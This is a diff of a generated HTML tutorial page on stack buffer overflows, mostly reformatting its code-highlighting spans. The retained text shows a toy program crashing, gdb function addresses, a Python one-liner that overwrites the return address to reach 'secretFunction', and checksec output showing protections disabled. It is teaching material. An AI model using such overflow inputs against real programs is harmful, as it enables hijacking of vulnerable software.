@@ -4,7 +4,7 @@
   <head>
     <meta charset="utf-8">
     <meta name="viewport" content="width=device-width, initial-scale=1.0">
-    <meta name="generator" content="Eleventy v3.0.0">
+    <meta name="generator" content="Eleventy v3.1.8">
     <title>Buffer Overflow</title>
     <link rel="stylesheet" href="/styles/style.css"/>
     <link rel="stylesheet" href="/styles/icons/iconism.css"/>
@@ -147,9 +147,9 @@ and maybe understand why those checks have been added over time.</p>
       <i class="icon icon-copy"></i>
     </button>
     <pre class="language-shell-session"><code class="language-shell-session"><span class="highlight-line"><span class="token command"><span class="token shell-symbol important">$</span> <span class="token bash language-bash">./buffer-overflow </span></span></span>
-<span class="highlight-line"><span class="token output">Enter some text:</span>
-<span class="highlight-line">Test</span>
-<span class="highlight-line">You entered: Test</span></code></pre>
+<span class="highlight-line"><span class="token output">Enter some text:</span></span>
+<span class="highlight-line"><span class="token output">Test</span></span>
+<span class="highlight-line"><span class="token output">You entered: Test</span></span></code></pre>
 
     </div><p>A text more than 20 characters crashes the program, as expected:</p>
 <div class="code-block">
@@ -157,13 +157,13 @@ and maybe understand why those checks have been added over time.</p>
       <i class="icon icon-copy"></i>
     </button>
     <pre class="language-shell-session"><code class="language-shell-session"><span class="highlight-line"><span class="token command"><span class="token shell-symbol important">$</span> <span class="token bash language-bash">./buffer-overflow</span></span></span>
-<span class="highlight-line"><span class="token output">Enter some text:</span>
-<span class="highlight-line">AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA</span>
-<span class="highlight-line">You entered: AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA</span>
-<span class="highlight-line">fish: Job 1, './buffer-overflow' terminated by signal SIGSEGV (Adressbereichsfehler)</span>
-<span class="highlight-line"></span>
-<span class="highlight-line"></span><span class="token command"><span class="token shell-symbol important">$</span> <span class="token bash language-bash"><span class="token builtin class-name">echo</span> <span class="token variable">$status</span></span></span></span>
-<span class="highlight-line"><span class="token output">139</span></code></pre>
+<span class="highlight-line"><span class="token output">Enter some text:</span></span>
+<span class="highlight-line"><span class="token output">AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA</span></span>
+<span class="highlight-line"><span class="token output">You entered: AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA</span></span>
+<span class="highlight-line"><span class="token output">fish: Job 1, './buffer-overflow' terminated by signal SIGSEGV (Adressbereichsfehler)</span></span>
+<span class="highlight-line"><span class="token output"></span></span>
+<span class="highlight-line"><span class="token output"></span><span class="token command"><span class="token shell-symbol important">$</span> <span class="token bash language-bash"><span class="token builtin class-name">echo</span> <span class="token variable">$status</span></span></span></span>
+<span class="highlight-line"><span class="token output">139</span></span></code></pre>
 
     </div><p>Note: It still manages to output the text, before crashing.</p>
 <h1 id="evan's-debugger" tabindex="-1">4. Evan's Debugger <a class="header-anchor" href="#evan's-debugger" aria-hidden="true"><svg viewBox="0 0 16 16" version="1.1" width="16" height="16" aria-hidden="true"><path fill-rule="evenodd" d="M7.775 3.275a.75.75 0 001.06 1.06l1.25-1.25a2 2 0 112.83 2.83l-2.5 2.5a2 2 0 01-2.83 0 .75.75 0 00-1.06 1.06 3.5 3.5 0 004.95 0l2.5-2.5a3.5 3.5 0 00-4.95-4.95l-1.25 1.25zm-4.69 9.64a2 2 0 010-2.83l2.5-2.5a2 2 0 012.83 0 .75.75 0 001.06-1.06 3.5 3.5 0 00-4.95 0l-2.5 2.5a3.5 3.5 0 004.95 4.95l1.25-1.25a.75.75 0 00-1.06-1.06l-1.25 1.25a2 2 0 01-2.83 0z"></path></svg></a></h1>
@@ -184,29 +184,29 @@ In order to do that, we need to know it's address.</p>
       <i class="icon icon-copy"></i>
     </button>
     <pre class="language-shell-session"><code class="language-shell-session"><span class="highlight-line"><span class="token command"><span class="token shell-symbol important">$</span> <span class="token bash language-bash">gdb <span class="token parameter variable">-batch</span> <span class="token parameter variable">-ex</span> <span class="token string">"info functions"</span> <span class="token parameter variable">-ex</span> quit ./buffer-overflow</span></span></span>
-<span class="highlight-line"><span class="token output">All defined functions:</span>
-<span class="highlight-line"></span>
-<span class="highlight-line">Non-debugging symbols:</span>
-<span class="highlight-line">0x08049000  _init</span>
-<span class="highlight-line">0x08049040  printf@plt</span>
-<span class="highlight-line">0x08049050  puts@plt</span>
-<span class="highlight-line">0x08049060  __libc_start_main@plt</span>
-<span class="highlight-line">0x08049070  __isoc99_scanf@plt</span>
-<span class="highlight-line">0x08049080  _start</span>
-<span class="highlight-line">0x080490c0  _dl_relocate_static_pie</span>
-<span class="highlight-line">0x080490d0  __x86.get_pc_thunk.bx</span>
-<span class="highlight-line">0x080490e0  deregister_tm_clones</span>
-<span class="highlight-line">0x08049120  register_tm_clones</span>
-<span class="highlight-line">0x08049160  __do_global_dtors_aux</span>
-<span class="highlight-line">0x08049190  frame_dummy</span>
-<span class="highlight-line">0x08049196  secretFunction</span>
-<span class="highlight-line">0x080491d2  echo</span>
-<span class="highlight-line">0x08049228  main</span>
-<span class="highlight-line">0x08049244  __x86.get_pc_thunk.ax</span>
-<span class="highlight-line">0x08049250  __libc_csu_init</span>
-<span class="highlight-line">0x080492c0  __libc_csu_fini</span>
-<span class="highlight-line">0x080492c5  __x86.get_pc_thunk.bp</span>
-<span class="highlight-line">0x080492cc  _fini</span></code></pre>
+<span class="highlight-line"><span class="token output">All defined functions:</span></span>
+<span class="highlight-line"><span class="token output"></span></span>
+<span class="highlight-line"><span class="token output">Non-debugging symbols:</span></span>
+<span class="highlight-line"><span class="token output">0x08049000  _init</span></span>
+<span class="highlight-line"><span class="token output">0x08049040  printf@plt</span></span>
+<span class="highlight-line"><span class="token output">0x08049050  puts@plt</span></span>
+<span class="highlight-line"><span class="token output">0x08049060  __libc_start_main@plt</span></span>
+<span class="highlight-line"><span class="token output">0x08049070  __isoc99_scanf@plt</span></span>
+<span class="highlight-line"><span class="token output">0x08049080  _start</span></span>
+<span class="highlight-line"><span class="token output">0x080490c0  _dl_relocate_static_pie</span></span>
+<span class="highlight-line"><span class="token output">0x080490d0  __x86.get_pc_thunk.bx</span></span>
+<span class="highlight-line"><span class="token output">0x080490e0  deregister_tm_clones</span></span>
+<span class="highlight-line"><span class="token output">0x08049120  register_tm_clones</span></span>
+<span class="highlight-line"><span class="token output">0x08049160  __do_global_dtors_aux</span></span>
+<span class="highlight-line"><span class="token output">0x08049190  frame_dummy</span></span>
+<span class="highlight-line"><span class="token output">0x08049196  secretFunction</span></span>
+<span class="highlight-line"><span class="token output">0x080491d2  echo</span></span>
+<span class="highlight-line"><span class="token output">0x08049228  main</span></span>
+<span class="highlight-line"><span class="token output">0x08049244  __x86.get_pc_thunk.ax</span></span>
+<span class="highlight-line"><span class="token output">0x08049250  __libc_csu_init</span></span>
+<span class="highlight-line"><span class="token output">0x080492c0  __libc_csu_fini</span></span>
+<span class="highlight-line"><span class="token output">0x080492c5  __x86.get_pc_thunk.bp</span></span>
+<span class="highlight-line"><span class="token output">0x080492cc  _fini</span></span></code></pre>
 
     </div><h1 id="the-payload" tabindex="-1">6. The payload <a class="header-anchor" href="#the-payload" aria-hidden="true"><svg viewBox="0 0 16 16" version="1.1" width="16" height="16" aria-hidden="true"><path fill-rule="evenodd" d="M7.775 3.275a.75.75 0 001.06 1.06l1.25-1.25a2 2 0 112.83 2.83l-2.5 2.5a2 2 0 01-2.83 0 .75.75 0 00-1.06 1.06 3.5 3.5 0 004.95 0l2.5-2.5a3.5 3.5 0 00-4.95-4.95l-1.25 1.25zm-4.69 9.64a2 2 0 010-2.83l2.5-2.5a2 2 0 012.83 0 .75.75 0 001.06-1.06 3.5 3.5 0 00-4.95 0l-2.5 2.5a3.5 3.5 0 004.95 4.95l1.25-1.25a.75.75 0 00-1.06-1.06l-1.25 1.25a2 2 0 01-2.83 0z"></path></svg></a></h1>
 <p>Now, we need to know where exactly to put the address in our input text.
@@ -224,11 +224,11 @@ We need to write 32 bytes (any bytes) followed by 0x08049196 into the <code clas
       <i class="icon icon-copy"></i>
     </button>
     <pre class="language-shell-session"><code class="language-shell-session"><span class="highlight-line"><span class="token command"><span class="token shell-symbol important">$</span> <span class="token bash language-bash">python <span class="token parameter variable">-c</span> <span class="token string">'import sys; sys.stdout.buffer.write(b"a"*32 + b"\x96\x91\x04\x08")'</span> <span class="token operator">|</span> ./buffer-overflow </span></span></span>
-<span class="highlight-line"><span class="token output">Enter some text:</span>
-<span class="highlight-line">You entered: aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa��</span>
-<span class="highlight-line">Congratulations!</span>
-<span class="highlight-line">You have entered in the secret function!</span>
-<span class="highlight-line">fish: Process 17504, './buffer-overflow' from job 1, 'python -c 'import sys; sys.stdo…' terminated by signal SIGSEGV (Adressbereichsfehler)</span></code></pre>
+<span class="highlight-line"><span class="token output">Enter some text:</span></span>
+<span class="highlight-line"><span class="token output">You entered: aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa��</span></span>
+<span class="highlight-line"><span class="token output">Congratulations!</span></span>
+<span class="highlight-line"><span class="token output">You have entered in the secret function!</span></span>
+<span class="highlight-line"><span class="token output">fish: Process 17504, './buffer-overflow' from job 1, 'python -c 'import sys; sys.stdo…' terminated by signal SIGSEGV (Adressbereichsfehler)</span></span></code></pre>
 
     </div><p>Voilà. Now, the program still crashes, but our secret function was called before!</p>
 <p>Next challenge could be to build a payload which contains and executes own code,
@@ -295,12 +295,12 @@ Or at least we need to make sure the RETURN address is written to offset 0x20.</
       <i class="icon icon-copy"></i>
     </button>
     <pre class="language-shell-session"><code class="language-shell-session"><span class="highlight-line"><span class="token command"><span class="token shell-symbol important">$</span> <span class="token bash language-bash"><span class="token function">cat</span> payload.bin <span class="token operator">|</span> ./buffer-overflow</span></span></span>
-<span class="highlight-line"><span class="token output">Enter some text:</span>
-<span class="highlight-line">You entered: �9����P����P�!�H����XX����</span>
-<span class="highlight-line">XX</span>
-<span class="highlight-line"></span>
-<span class="highlight-line"></span><span class="token command"><span class="token shell-symbol important">$</span> <span class="token bash language-bash"><span class="token builtin class-name">echo</span> <span class="token variable">$status</span></span></span></span>
-<span class="highlight-line"><span class="token output">0</span></code></pre>
+<span class="highlight-line"><span class="token output">Enter some text:</span></span>
+<span class="highlight-line"><span class="token output">You entered: �9����P����P�!�H����XX����</span></span>
+<span class="highlight-line"><span class="token output">XX</span></span>
+<span class="highlight-line"><span class="token output"></span></span>
+<span class="highlight-line"><span class="token output"></span><span class="token command"><span class="token shell-symbol important">$</span> <span class="token bash language-bash"><span class="token builtin class-name">echo</span> <span class="token variable">$status</span></span></span></span>
+<span class="highlight-line"><span class="token output">0</span></span></code></pre>
 
     </div><h1 id="security" tabindex="-1">9. Security <a class="header-anchor" href="#security" aria-hidden="true"><svg viewBox="0 0 16 16" version="1.1" width="16" height="16" aria-hidden="true"><path fill-rule="evenodd" d="M7.775 3.275a.75.75 0 001.06 1.06l1.25-1.25a2 2 0 112.83 2.83l-2.5 2.5a2 2 0 01-2.83 0 .75.75 0 00-1.06 1.06 3.5 3.5 0 004.95 0l2.5-2.5a3.5 3.5 0 00-4.95-4.95l-1.25 1.25zm-4.69 9.64a2 2 0 010-2.83l2.5-2.5a2 2 0 012.83 0 .75.75 0 001.06-1.06 3.5 3.5 0 00-4.95 0l-2.5 2.5a3.5 3.5 0 004.95 4.95l1.25-1.25a.75.75 0 00-1.06-1.06l-1.25 1.25a2 2 0 01-2.83 0z"></path></svg></a></h1>
 <ul>
@@ -343,8 +343,8 @@ In our example, we explicitly marked the stack as executable via <code class="la
       <i class="icon icon-copy"></i>
     </button>
     <pre class="language-shell-session"><code class="language-shell-session"><span class="highlight-line"><span class="token command"><span class="token shell-symbol important">$</span> <span class="token bash language-bash">checksec <span class="token parameter variable">--file</span><span class="token operator">=</span>./buffer-overflow</span></span></span>
-<span class="highlight-line"><span class="token output">RELRO           STACK CANARY      NX            PIE             RPATH      RUNPATH	Symbols		FORTIFY	Fortified	Fortifiable	FILE</span>
-<span class="highlight-line">Partial RELRO   No canary found   NX disabled   No PIE          No RPATH   No RUNPATH   50) Symbols	  No	0		1		./buffer-overflow</span></code></pre>
+<span class="highlight-line"><span class="token output">RELRO           STACK CANARY      NX            PIE             RPATH      RUNPATH	Symbols		FORTIFY	Fortified	Fortifiable	FILE</span></span>
+<span class="highlight-line"><span class="token output">Partial RELRO   No canary found   NX disabled   No PIE          No RPATH   No RUNPATH   50) Symbols	  No	0		1		./buffer-overflow</span></span></code></pre>
 
     </div>
 
